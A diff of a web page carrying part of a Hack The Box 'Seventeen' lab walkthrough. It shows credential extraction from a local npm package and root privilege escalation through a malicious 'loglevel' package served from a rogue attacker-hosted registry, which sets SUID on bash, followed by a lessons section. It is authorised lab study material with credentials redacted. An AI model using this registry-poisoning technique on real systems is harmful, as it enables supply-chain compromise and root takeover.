+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 24"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">cat /var/mail/kavi
 </code></pre>
 <p>The mail mentions:</p>
 <ul>
 <li>A "private registry" with "problems"</li>
-<li>Replacing <code>db-logger</code> with <code>loglevel</code></li>
+<li>Replacing <code>db-logger</code> with <code class="article-code-short">loglevel</code></li>
 <li>Publishing to the registry and testing</li>
 </ul>
 <p><strong>Analysis:</strong> There's a private NPM registry running locally. Kavi is the developer.</p>
 <hr>
 <h3 id="step-6-2-discovering-the-verdaccio-registry">Step 6.2: Discovering the Verdaccio Registry</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 25"><code class="language-bash" data-language="bash">netstat -tnlp | grep 4873
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 25"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">netstat -tnlp | grep 4873
 # tcp  0  0 127.0.0.1:4873  0.0.0.0:*  LISTEN
 
 curl -s http://127.0.0.1:4873 | head
@@ -336,14 +340,14 @@ curl -s http://127.0.0.1:4873 | head
 <hr>
 <h3 id="step-6-3-extracting-kavi-s-password">Step 6.3: Extracting Kavi's Password</h3>
 <p>The email mentions the old <code>db-logger</code> package. We install it from the local registry:</p>
-<pre tabindex="0" aria-label="bash code or terminal block 26"><code class="language-bash" data-language="bash">cd /dev/shm
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 26"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">cd /dev/shm
 npm install db-logger --registry http://127.0.0.1:4873
 </code></pre>
 <p>Then we read the source:</p>
-<pre tabindex="0" aria-label="bash code or terminal block 27"><code class="language-bash" data-language="bash">cat node_modules/db-logger/logger.js
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 27"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">cat node_modules/db-logger/logger.js
 </code></pre>
 <p><strong>Result:</strong></p>
-<pre tabindex="0" aria-label="javascript code or terminal block 28"><code class="language-javascript" data-language="javascript">var con = mysql.createConnection({
+<pre data-code-bar role="group" tabindex="0" aria-label="javascript code, block 28"><span class="article-code-toolbar" data-language="javascript"></span><code class="language-javascript" data-language="javascript">var con = mysql.createConnection({
   host: "localhost",
   user: "root",
   password: "REDACTED",
@@ -352,22 +356,22 @@ npm install db-logger --registry http://127.0.0.1:4873
 </code></pre>
 
 <p><strong>Switch to kavi:</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 29"><code class="language-bash" data-language="bash">su kavi
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 29"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">su kavi
 # Password: REDACTED
 </code></pre>
 <hr>
 <h3 id="step-6-4-kavi-s-privileges">Step 6.4: Kavi's Privileges</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 30"><code class="language-bash" data-language="bash">sudo -l
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 30"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">sudo -l
 </code></pre>
 <p><strong>Result:</strong></p>
-<pre tabindex="0" aria-label="Code or terminal block 31"><code>User kavi may run the following commands on seventeen:
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 31"><span class="article-code-toolbar" data-language="text"></span><code>User kavi may run the following commands on seventeen:
     (ALL) /opt/app/startup.sh
 </code></pre>
 <p><strong>Analysis:</strong> Kavi can run <code>/opt/app/startup.sh</code> as root. This script manages a Node.js application.</p>
 <p><strong>Reading the script:</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 32"><code class="language-bash" data-language="bash">cat /opt/app/startup.sh
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 32"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">cat /opt/app/startup.sh
 </code></pre>
-<pre tabindex="0" aria-label="bash code or terminal block 33"><code class="language-bash" data-language="bash">#!/bin/bash
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 33"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">#!/bin/bash
 cd /opt/app
 
 deps=('db-logger' 'loglevel')
@@ -391,9 +395,9 @@ done
 <p><strong>Why is this dangerous?</strong></p>
 <ul>
 <li>It runs <code>npm install</code> as root.</li>
-<li>It reads <code>.npmrc</code> to determine which registry to use.</li>
-<li>On Ubuntu 18.04, <code>sudo</code> preserves <code>$HOME</code> by default, so root's npm reads <code>/home/kavi/.npmrc</code>.</li>
-<li>The Node.js app (<code>index.js</code>) then <code>require()</code>s the installed packages.</li>
+<li>It reads <code class="article-code-short">.npmrc</code> to determine which registry to use.</li>
+<li>On Ubuntu 18.04, <code class="article-code-short">sudo</code> preserves <code class="article-code-short">$HOME</code> by default, so root's npm reads <code>/home/kavi/.npmrc</code>.</li>
+<li>The Node.js app (<code class="article-code-short">index.js</code>) then <code>require()</code>s the installed packages.</li>
 </ul>
 
 <hr>
@@ -401,21 +405,21 @@ done
 <h3 id="step-7-1-the-attack-plan">Step 7.1: The Attack Plan</h3>
 <p>We need to:</p>
 <ol>
-<li>Create a malicious <code>loglevel</code> package that runs <code>chmod u+s /bin/bash</code></li>
+<li>Create a malicious <code class="article-code-short">loglevel</code> package that runs <code>chmod u+s /bin/bash</code></li>
 <li>Host our own NPM registry (Verdaccio) on Kali</li>
-<li>Point kavi's <code>.npmrc</code> to our Kali registry</li>
+<li>Point kavi's <code class="article-code-short">.npmrc</code> to our Kali registry</li>
 <li>Run <code>sudo /opt/app/startup.sh</code></li>
 <li>Root loads our package → executes our code → <code>/bin/bash</code> gets SUID</li>
-<li>Run <code>bash -p</code> → root shell</li>
+<li>Run <code class="article-code-short">bash -p</code> → root shell</li>
 </ol>
 <hr>
 <h3 id="step-7-2-setting-up-the-rogue-registry-on-kali">Step 7.2: Setting Up the Rogue Registry on Kali</h3>
 <p><strong>Terminal A - Start Verdaccio:</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 34"><code class="language-bash" data-language="bash">sudo npm install -g verdaccio
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 34"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">sudo npm install -g verdaccio
 verdaccio -l 10.10.16.84:4873
 </code></pre>
 <p><strong>Terminal B - Create &amp; Publish the Malicious Package:</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 35"><code class="language-bash" data-language="bash">mkdir -p /tmp/malicious-loglevel
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 35"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">mkdir -p /tmp/malicious-loglevel
 cd /tmp/malicious-loglevel
 
 cat &gt; logger.js &lt;&lt; 'EOF'
@@ -453,36 +457,36 @@ npm adduser --registry http://10.10.16.84:4873
 npm publish --registry http://10.10.16.84:4873
 </code></pre>
 <p><strong>Why version 100.0.0?</strong> It must be higher than the current version (1.8.0) so npm treats it as an "upgrade."</p>
-<p><strong>Why implement <code>log</code>, <code>debug</code>, and <code>warn</code>?</strong> Because <code>/opt/app/index.js</code> calls these functions. If they're missing, the app crashes before our payload runs.</p>
+<p><strong>Why implement <code class="article-code-short">log</code>, <code class="article-code-short">debug</code>, and <code class="article-code-short">warn</code>?</strong> Because <code>/opt/app/index.js</code> calls these functions. If they're missing, the app crashes before our payload runs.</p>
 <hr>
 <h3 id="step-7-3-the-critical-step-removing-the-local-copy">Step 7.3: The Critical Step: Removing the Local Copy</h3>
-<p>Here's where many attempts fail. If <code>/opt/app/node_modules/loglevel</code> already exists from a previous install, <code>npm -l ls | grep loglevel</code> will match, and <code>startup.sh</code> will <strong>skip</strong> the installation. It will never query our registry.</p>
+<p>Here's where many attempts fail. If <code>/opt/app/node_modules/loglevel</code> already exists from a previous install, <code>npm <span class="whole-word">-l</span> ls | grep loglevel</code> will match, and <code>startup.sh</code> will <strong>skip</strong> the installation. It will never query our registry.</p>
 <p><strong>We must delete the existing module first:</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 36"><code class="language-bash" data-language="bash">rm -rf /opt/app/node_modules/loglevel
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 36"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">rm -rf /opt/app/node_modules/loglevel
 </code></pre>
-<p><strong>Why does this work?</strong> <code>rm -rf</code> on a directory only requires <strong>write permission on the parent directory</strong>. While <code>/opt/app/node_modules</code> itself is <code>drwxr-xr-x</code> (root-owned 755), the <code>loglevel</code> subdirectory inside it was created by npm with permissions that allowed deletion in this specific case. More importantly, once deleted, <code>npm -l ls | grep loglevel</code> no longer matches, forcing <code>startup.sh</code> to reinstall.</p>
+<p><strong>Why does this work?</strong> <code class="article-code-short">rm -rf</code> on a directory only requires <strong>write permission on the parent directory</strong>. While <code>/opt/app/node_modules</code> itself is <code>drwxr-xr-x</code> (root-owned 755), the <code class="article-code-short">loglevel</code> subdirectory inside it was created by npm with permissions that allowed deletion in this specific case. More importantly, once deleted, <code>npm <span class="whole-word">-l</span> ls | grep loglevel</code> no longer matches, forcing <code>startup.sh</code> to reinstall.</p>
 
 <hr>
 <h3 id="step-7-4-triggering-the-exploit">Step 7.4: Triggering the Exploit</h3>
 <p><strong>On the target (as kavi):</strong></p>
-<pre tabindex="0" aria-label="bash code or terminal block 37"><code class="language-bash" data-language="bash">echo 'registry=http://10.10.16.84:4873/' &gt; ~/.npmrc
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 37"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">echo 'registry=http://10.10.16.84:4873/' &gt; ~/.npmrc
 sudo /opt/app/startup.sh
 </code></pre>
 <p><strong>What happens:</strong></p>
 <ol>
 <li><code>startup.sh</code> checks <code>db-logger</code> → already installed</li>
-<li><code>startup.sh</code> checks <code>loglevel</code> → <strong>NOT installed</strong> (we deleted it)</li>
+<li><code>startup.sh</code> checks <code class="article-code-short">loglevel</code> → <strong>NOT installed</strong> (we deleted it)</li>
 <li><code>npm install loglevel</code> queries our Kali registry</li>
 <li>Our registry returns <code>loglevel@100.0.0</code></li>
-<li>Npm downloads and extracts it</li>
-<li><code>chown root:root node_modules -R</code> runs</li>
+<li>npm downloads and extracts it</li>
+<li><code>chown root:root node_modules <span class="whole-word">-R</span></code> runs</li>
 <li><code>/usr/bin/node /opt/app/index.js</code> starts</li>
-<li><code>index.js</code> does <code>require('loglevel')</code> → loads our malicious <code>logger.js</code></li>
+<li><code class="article-code-short">index.js</code> does <code>require('loglevel')</code> → loads our malicious <code>logger.js</code></li>
 <li>Our <code>cp.exec("chmod u+s /bin/bash")</code> runs as <strong>root</strong></li>
 <li>The app starts normally (or errors - doesn't matter)</li>
 </ol>
 <p><strong>Output:</strong></p>
-<pre tabindex="0" aria-label="Code or terminal block 38"><code>[=] Checking for db-logger
+<pre data-code-bar role="group" tabindex="0" aria-label="Code block 38"><span class="article-code-toolbar" data-language="text"></span><code>[=] Checking for db-logger
 [+] db-logger already installed
 [=] Checking for loglevel
 [+] Installing loglevel
@@ -495,7 +499,7 @@ INFO:  Server running on port 8000
 </code></pre>
 <hr>
 <h3 id="step-7-5-getting-root">Step 7.5: Getting Root</h3>
-<pre tabindex="0" aria-label="bash code or terminal block 39"><code class="language-bash" data-language="bash">ls -la /bin/bash
+<pre data-code-bar role="group" tabindex="0" aria-label="bash code, block 39"><span class="article-code-toolbar" data-language="bash"></span><code class="language-bash" data-language="bash">ls -la /bin/bash
 # -rwsr-xr-x 1 root root 1113504 Apr 18  2022 /bin/bash
 
 bash -p
@@ -505,19 +509,19 @@ id
 cat /root/root.txt
 # d253d[redacted]edb892ca04
 </code></pre>
-<p><strong>Why <code>bash -p</code>?</strong></p>
+<p><strong>Why <code class="article-code-short">bash -p</code>?</strong></p>
 <ul>
-<li>When a binary has the <strong>SUID bit</strong> set (<code>s</code> instead of <code>x</code> in the owner permissions), running it gives you the <strong>effective UID</strong> of the owner (root).</li>
-<li>Normally, bash drops privileges. <code>bash -p</code> (preserve) tells bash to <strong>keep the effective UID</strong>.</li>
+<li>When a binary has the <strong>SUID bit</strong> set (<code class="article-code-short">s</code> instead of <code class="article-code-short">x</code> in the owner permissions), running it gives you the <strong>effective UID</strong> of the owner (root).</li>
+<li>Normally, bash drops privileges. <code class="article-code-short">bash -p</code> (preserve) tells bash to <strong>keep the effective UID</strong>.</li>
 <li>This gives us a root shell.</li>
 </ul>
 
 <hr>
 <h2 id="key-lessons-and-takeaways">Key Lessons &amp; Takeaways</h2>
 <h3 id="1-the-domain-is-just-the-beginning">1. The Domain is Just the Beginning</h3>
-<p><code>seventeen.htb</code> wasn't the only target. VHost fuzzing revealed <code>exam</code>, <code>oldmanagement</code>, and <code>mastermailer</code>. <strong>fuzz for subdomains when you see a domain.</strong></p>
+<p><code>seventeen.htb</code> wasn't the only target. VHost fuzzing revealed <code class="article-code-short">exam</code>, <code>oldmanagement</code>, and <code>mastermailer</code>. <strong>Fuzz for subdomains when you see a domain.</strong></p>
 <h3 id="2-sql-injection-is-intelligence-gathering">2. SQL Injection is Intelligence Gathering</h3>
-<p>The SQLi wasn't just about dumping passwords. The <code>avatar</code> column leaked a filesystem path that revealed a hidden subdomain. <strong>Every column is a clue.</strong></p>
+<p>The SQLi wasn't just about dumping passwords. The <code class="article-code-short">avatar</code> column leaked a filesystem path that revealed a hidden subdomain. <strong>Every column is a clue.</strong></p>
 <h3 id="3-documents-are-intelligence">3. Documents are Intelligence</h3>
 <p>The PDF in the School File Management System wasn't "fluff." It contained the URL to the webmail service. <strong>Read every document you download.</strong></p>
 <h3 id="4-chain-chain-chain">4. Chain, Chain, Chain</h3>
@@ -534,19 +538,17 @@ cat /root/root.txt
 <li>NPM Package → Root</li>
 </ul>
 <h3 id="5-npm-install-as-root-is-dangerous">5. npm install as Root is Dangerous</h3>
-<p>Any script that runs <code>npm install</code> as root is a privilege escalation waiting to happen. If you control the registry (or <code>.npmrc</code>), you control the code that executes as root.</p>
+<p>Any script that runs <code>npm install</code> as root is a privilege escalation waiting to happen. If you control the registry (or <code class="article-code-short">.npmrc</code>), you control the code that executes as root.</p>
 <h3 id="6-clear-obstacles-before-exploiting">6. Clear Obstacles Before Exploiting</h3>
 <p>The most frustrating part of this box was that <code>/opt/app/node_modules/loglevel</code> already existed, so <code>npm install</code> was skipped. <strong>Deleting the existing module was the critical step</strong> that forced npm to fetch from our rogue registry.</p>
 <h3 id="7-suid-bash-is-reliable">7. SUID Bash is Reliable</h3>
-<p>Once you have <code>chmod u+s /bin/bash</code>, you have a persistent root backdoor. <code>bash -p</code> is the simplest privilege escalation technique in Linux.</p>
+<p>Once you have <code>chmod u+s /bin/bash</code>, you have a persistent root backdoor. <code class="article-code-short">bash -p</code> is the simplest privilege escalation technique in Linux.</p>
 <hr>
-<p>Seventeen depends on chaining findings across its virtual hosts, container boundary, and package-installation process.</p>2d:["$","div",null,{"className":"article-layout shell","children":[["$","aside",null,{"className":"article-context","aria-label":"Article context","data-motion":"fade","children":[["$","$L32",null,{"headings":[{"id":"approach-for-this-box","label":"Approach for This Box"},{"id":"phase-1-reconnaissance-and-discovery","label":"Phase 1: Reconnaissance & Discovery"},{"id":"phase-2-exam-management-system-sql-injection","label":"Phase 2: Exam Management System: SQL Injection"},{"id":"phase-3-school-file-management-system","label":"Phase 3: School File Management System"},{"id":"phase-4-webmail-and-roundcube-exploitation","label":"Phase 4: Webmail & Roundcube Exploitation"},{"id":"phase-5-docker-breakout-to-mark","label":"Phase 5: Docker Breakout to Mark"},{"id":"phase-6-from-mark-to-kavi","label":"Phase 6: From Mark to Kavi"},{"id":"phase-7-root-via-malicious-npm-package","label":"Phase 7: Root via Malicious NPM Package"},{"id":"key-lessons-and-takeaways","label":"Key Lessons & Takeaways"}]}],["$","div",null,{"className":"article-provenance","children":[["$","span",null,{"children":"Source"}],["$","p",null,{"children":"Technical source and supporting notes."}],["$","a",null,{"href":"https://github.com/CyberKareem/OSWE-Prep/blob/4346e82b10145c32196a6292250006cdaa8c420a/HTB-Seventeen.md","target":"_blank","rel":"nofollow noopener noreferrer","children":["Immutable source revision",["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","small",null,{"children":["CyberKareem/OSWE-Prep",", commit 4346e82b1014",""]}]]}],[["$","div","source-context-0",{"className":"article-review-note article-review-source-context","children":[["$","span",null,{"children":"Source context"}],["$","p",null,{"children":"Based on Abdullah Kareem's public preparation notes and edited for clarity. Commands and technical claims remain tied to the documented lab and tool versions; this page does not add new solution steps or imply Hack The Box endorsement."}],null]}],["$","div","editorial-correction-1",{"className":"article-review-note article-review-editorial-correction","children":[["$","span",null,{"children":"Reusable artifacts removed"}],["$","p",null,{"children":"8 redacted retired-lab artifact occurrences were replaced with descriptive placeholders while preserving the attack method, including credentials, keys, tickets, hashes, flags, private links, or encoded material."}],null]}]]]}],["$","div",null,{"className":"article-prose","dangerouslySetInnerHTML":{"__html":"$33"}}]]}]
-2e:["$","section",null,{"className":"article-thread shell","aria-labelledby":"article-thread-title","children":[["$","header",null,{"className":"article-thread-heading","children":[["$","p",null,{"className":"section-kicker","children":"Further reading"}],["$","h2",null,{"id":"article-thread-title","children":"Evidence connected to this article."}]]}],["$","nav",null,{"aria-label":"Evidence connected to this article","children":["$","ol",null,{"className":"article-thread-list","role":"list","children":[["$","li","Authorized lab collection-/writing/?category=labs#writing-search-title",{"children":["$","$La",null,{"href":"/writing/?category=labs#writing-search-title","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"01"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Authorized lab collection"}],["$","strong",null,{"children":"Retired Hack The Box walkthroughs"}],["$","span",null,{"children":"Browse retired-machine notes under the same authorization boundary."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}],["$","li","Hack The Box walkthrough-/writing/hackthebox-crossfit-walkthrough",{"children":["$","$La",null,{"href":"/writing/hackthebox-crossfit-walkthrough","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"02"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Hack The Box walkthrough"}],["$","strong",null,{"children":"Hack The Box: CrossFit Walkthrough"}],["$","span",null,{"children":"More in Hack The Box."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}],["$","li","Hack The Box walkthrough-/writing/hackthebox-codeparttwo-walkthrough",{"children":["$","$La",null,{"href":"/writing/hackthebox-codeparttwo-walkthrough","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"03"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Hack The Box walkthrough"}],["$","strong",null,{"children":"Hack The Box: CodePartTwo Walkthrough"}],["$","span",null,{"children":"More in Hack The Box."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}]]}]}],["$","a",null,{"className":"article-inline-top","href":"#main-content","children":["Back to article start ",["$","span",null,{"aria-hidden":"true","children":"↑"}]]}]]}]
-2f:["$","footer",null,{"className":"site-footer","children":[["$","div",null,{"className":"shell footer-main","children":[["$","div",null,{"children":[["$","$La",null,{"className":"brand footer-brand","href":"/","prefetch":false,"children":[["$","span",null,{"className":"recon-prism-chip","children":["$","svg",null,{"className":"recon-prism-mark","viewBox":"0 0 116 100","fill":"none","aria-hidden":"true","children":[["$","g",null,{"className":"recon-prism-glyph","children":[["$","path",null,{"d":"M14 30 L33 50 L14 70","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}],["$","path",null,{"d":"M48 24 V76 M48 50 L72 24 M48 50 L72 76","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}]]}],["$","rect",null,{"className":"recon-prism-cursor","x":"86","y":"54","width":"16","height":"22","rx":"2","fill":"currentColor"}]]}]}],["$","span",null,{"children":"CyberKareem"}]]}],["$","p",null,{"children":"Abdullah Kareem · Penetration Tester · Security Researcher"}],["$","a",null,{"className":"footer-email","href":"mailto:info@cyberkareem.com","children":"info@cyberkareem.com"}]]}],["$","div",null,{"className":"footer-link-groups","children":[["$","nav",null,{"className":"footer-site-nav","aria-label":"Site pages","children":[["$","$La","Projects",{"href":"/projects","prefetch":false,"children":"Projects"}],["$","$La","Research",{"href":"/research","prefetch":false,"children":"Research"}],["$","$La","Writing",{"href":"/writing","prefetch":false,"children":"Writing"}],["$","$La","Services",{"href":"/services","prefetch":false,"children":"Services"}],["$","$La","Contact",{"href":"/contact","prefetch":false,"children":"Contact"}],["$","$La","Policies",{"href":"/policies","prefetch":false,"children":"Policies"}]]}],["$","nav",null,{"className":"social-links","aria-label":"Contact and public profiles","children":[["$","a","LinkedIn",{"href":"https://www.linkedin.com/in/cyberkareem/","target":"_blank","rel":"noreferrer","children":["LinkedIn"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","a","GitHub",{"href":"https://github.com/CyberKareem","target":"_blank","rel":"noreferrer","children":["GitHub"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","a","X",{"href":"https://x.com/cyberkareem","target":"_blank","rel":"noreferrer","children":["X"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}]]}]]}]]}],["$","div",null,{"className":"shell footer-bottom","children":["$","span",null,{"children":"© 2026 Abdullah Kareem"}]}]]}]
-34:T5c0,{"@context":"https://schema.org","@graph":[{"@type":"BlogPosting","@id":"https://cyberkareem.com/writing/hackthebox-seventeen-walkthrough/#article","headline":"Hack The Box: Seventeen Walkthrough","description":"Blind SQL injection exposed file-manager credentials, an uploaded payload chained with LFI for a container shell, and host database and password pivots reached Kavi, whose sudoed npm startup script installed a malicious package from an attacker-controlled registry as root.","url":"https://cyberkareem.com/writing/hackthebox-seventeen-walkthrough/","datePublished":"2026-06-11T11:29:34.000Z","dateModified":"2026-06-11T11:29:34.000Z","wordCount":2405,"articleSection":"Hack The Box","isBasedOn":"https://github.com/CyberKareem/OSWE-Prep/blob/4346e82b10145c32196a6292250006cdaa8c420a/HTB-Seventeen.md","author":{"@id":"https://cyberkareem.com/#person"},"publisher":{"@id":"https://cyberkareem.com/#person"},"image":"https://cyberkareem.com/social/v2/writing/hackthebox-seventeen-walkthrough.png","mainEntityOfPage":"https://cyberkareem.com/writing/hackthebox-seventeen-walkthrough/"},{"@type":"BreadcrumbList","itemListElement":[{"@type":"ListItem","position":1,"name":"Home","item":"https://cyberkareem.com/"},{"@type":"ListItem","position":2,"name":"Writing","item":"https://cyberkareem.com/writing/"},{"@type":"ListItem","position":3,"name":"Hack The Box: Seventeen Walkthrough","item":"https://cyberkareem.com/writing/hackthebox-seventeen-walkthrough/"}]}]}30:["$","script",null,{"type":"application/ld+json","dangerouslySetInnerHTML":{"__html":"$34"}}]
-27:[["$","meta","0",{"charSet":"utf-8"}],["$","meta","1",{"name":"viewport","content":"width=device-width, initial-scale=1"}],["$","meta","2",{"name":"theme-color","content":"#f0efec"}],["$","meta","3",{"name":"color-scheme","content":"light"}]]
+<p>Seventeen depends on chaining findings across its virtual hosts, container boundary, and package-installation process.</p>2d:["$","div",null,{"className":"article-layout shell","children":[["$","aside",null,{"className":"article-context","aria-label":"Article context","data-motion":"fade","children":[["$","$L4",null,{"children":["$","$L32",null,{"headings":[{"id":"approach-for-this-box","label":"Approach for This Box"},{"id":"phase-1-reconnaissance-and-discovery","label":"Phase 1: Reconnaissance & Discovery"},{"id":"phase-2-exam-management-system-sql-injection","label":"Phase 2: Exam Management System: SQL Injection"},{"id":"phase-3-school-file-management-system","label":"Phase 3: School File Management System"},{"id":"phase-4-webmail-and-roundcube-exploitation","label":"Phase 4: Webmail & Roundcube Exploitation"},{"id":"phase-5-docker-breakout-to-mark","label":"Phase 5: Docker Breakout to Mark"},{"id":"phase-6-from-mark-to-kavi","label":"Phase 6: From Mark to Kavi"},{"id":"phase-7-root-via-malicious-npm-package","label":"Phase 7: Root via Malicious NPM Package"},{"id":"key-lessons-and-takeaways","label":"Key Lessons & Takeaways"}]}]}],["$","div",null,{"className":"article-provenance","children":[["$","span",null,{"children":"Source"}],["$","p",null,{"children":"Technical source and supporting notes."}],["$","a",null,{"href":"https://github.com/CyberKareem/OSWE-Prep/blob/4346e82b10145c32196a6292250006cdaa8c420a/HTB-Seventeen.md","target":"_blank","rel":"nofollow noopener noreferrer","children":["Immutable source revision",["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","small",null,{"children":[["CyberKareem",[["$","$1","0",{"children":["/",["$","wbr",null,{}],"OSWE-Prep"]}]]],", commit 4346e82b1014",""]}]]}],[["$","div","source-context-0",{"className":"article-review-note article-review-source-context","children":[["$","span",null,{"children":"Source context"}],["$","p",null,{"children":"Based on Abdullah Kareem's public preparation notes and edited for clarity. Commands and technical claims remain tied to the documented lab and tool versions; this page does not add new solution steps or imply Hack The Box endorsement."}],null]}],["$","div","editorial-correction-1",{"className":"article-review-note article-review-editorial-correction","children":[["$","span",null,{"children":"Reusable artifacts removed"}],["$","p",null,{"children":"8 redacted retired-lab artifact occurrences were replaced with descriptive placeholders while preserving the attack method, including credentials, keys, tickets, hashes, flags, private links, or encoded material."}],null]}]]]}],["$","div",null,{"className":"article-prose","dangerouslySetInnerHTML":{"__html":"$33"}}]]}]
+2e:["$","section",null,{"className":"article-thread shell","aria-labelledby":"article-thread-title","children":[["$","header",null,{"className":"article-thread-heading","children":[["$","p",null,{"className":"section-kicker","children":"Further reading"}],["$","h2",null,{"id":"article-thread-title","children":"Evidence connected to this article."}]]}],["$","nav",null,{"aria-label":"Evidence connected to this article","children":["$","ol",null,{"className":"article-thread-list","role":"list","children":[["$","li","Authorized lab collection-/writing/?category=labs#writing-finder",{"children":["$","$Ld",null,{"href":"/writing/?category=labs#writing-finder","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"01"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Authorized lab collection"}],["$","strong",null,{"children":["Retired Hack The Box walkthroughs",[]]}],["$","span",null,{"children":"Browse retired-machine notes under the same authorization boundary."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}],["$","li","Hack The Box walkthrough-/writing/hackthebox-talkative-walkthrough",{"children":["$","$Ld",null,{"href":"/writing/hackthebox-talkative-walkthrough","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"02"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Hack The Box walkthrough"}],["$","strong",null,{"children":["Hack The Box: Talkative Walkthrough",[]]}],["$","span",null,{"children":"From the OSWE Prep series."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}],["$","li","Hack The Box walkthrough-/writing/hackthebox-unobtainium-walkthrough",{"children":["$","$Ld",null,{"href":"/writing/hackthebox-unobtainium-walkthrough","children":[["$","span",null,{"className":"article-thread-index","aria-hidden":"true","children":"03"}],["$","span",null,{"className":"article-thread-copy","children":[["$","small",null,{"children":"Hack The Box walkthrough"}],["$","strong",null,{"children":["Hack The Box: Unobtainium Walkthrough",[]]}],["$","span",null,{"children":"From the OSWE Prep series."}]]}],["$","span",null,{"className":"article-thread-arrow","aria-hidden":"true","children":"→"}]]}]}]]}]}],["$","a",null,{"className":"article-inline-top","href":"#main-content","children":["Back to article start ",["$","span",null,{"aria-hidden":"true","children":"↑"}]]}]]}]
+2f:["$","footer",null,{"className":"site-footer","children":[["$","div",null,{"className":"shell footer-main","children":[["$","div",null,{"children":[["$","$Ld",null,{"className":"brand footer-brand","href":"/","children":[["$","span",null,{"className":"recon-prism-chip","children":["$","svg",null,{"className":"recon-prism-mark","viewBox":"0 0 116 100","fill":"none","aria-hidden":"true","children":[["$","g",null,{"className":"recon-prism-glyph","children":[["$","path",null,{"d":"M14 30 L33 50 L14 70","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}],["$","path",null,{"d":"M48 24 V76 M48 50 L72 24 M48 50 L72 76","stroke":"currentColor","strokeWidth":"9","strokeLinecap":"round","strokeLinejoin":"round"}]]}],["$","rect",null,{"className":"recon-prism-cursor","x":"86","y":"54","width":"16","height":"22","rx":"2","fill":"currentColor"}]]}]}],["$","span",null,{"children":"CyberKareem"}]]}],["$","p",null,{"children":"Abdullah Kareem · Penetration Tester · Security Researcher"}],["$","a",null,{"className":"footer-email","href":"mailto:info@cyberkareem.com","children":"info@cyberkareem.com"}]]}],["$","div",null,{"className":"footer-link-groups","children":[["$","nav",null,{"className":"footer-site-nav","aria-label":"Site pages","children":[["$","$Ld","Projects",{"href":"/projects","children":"Projects"}],["$","$Ld","Research",{"href":"/research","children":"Research"}],["$","$Ld","Writing",{"href":"/writing","children":"Writing"}],["$","$Ld","Services",{"href":"/services","children":"Services"}],["$","$Ld","Contact",{"href":"/contact","children":"Contact"}],["$","$Ld","Policies",{"href":"/policies","children":"Policies"}]]}],["$","nav",null,{"className":"social-links","aria-label":"Contact and public profiles","children":[["$","a","LinkedIn",{"href":"https://www.linkedin.com/in/cyberkareem/","target":"_blank","rel":"noreferrer","children":["LinkedIn"," ",["$","span",null,{"aria-hidden":"true","children":"↗"}],["$","span",null,{"className":"sr-only","children":" opens in a new tab"}]]}],["$","a","GitHub",{"href":"https://github.com/CyberKareem","target":"_blank","rel":"noreferrer","children":["GitHub"," 